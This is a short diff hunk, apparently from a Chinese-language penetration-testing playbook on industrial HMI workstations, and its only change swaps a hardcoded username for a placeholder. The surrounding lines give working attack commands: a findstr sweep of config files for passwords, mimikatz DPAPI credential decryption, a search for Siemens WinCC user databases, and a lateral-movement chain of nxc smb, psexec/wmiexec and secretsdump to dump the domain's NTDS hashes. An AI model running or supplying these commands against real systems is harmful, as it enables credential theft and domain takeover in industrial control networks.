@@ -440,7 +440,7 @@ findstr /s /i /c:"Password" C:\*.config C:\*.xml C:\*.ini & findstr /s /i /c:"Da
 ```
 ```powershell
 Get-ChildItem "$env:APPDATA\Microsoft\Credentials" -Force
-.\mimikatz.exe "dpapi::cred /in:C:\Users\hmi\AppData\Local\Microsoft\Credentials\<GUID>" "exit"
+.\mimikatz.exe "dpapi::cred /in:C:\Users\<USER>\AppData\Local\Microsoft\Credentials\<GUID>" "exit"
 Get-ChildItem 'C:\Program Files (x86)\Siemens' -Recurse -Include *.db,*.mdf -ErrorAction SilentlyContinue   # WinCC 用户库
 ```
 拿到域账号后按常规横向：`nxc smb` 打点 → `psexec.py`/`wmiexec.py` 执行 → `secretsdump.py -just-dc` 拖 NTDS。HMI 账号常在域内 `Operators` 组，同权限的 IT 主机一堆。
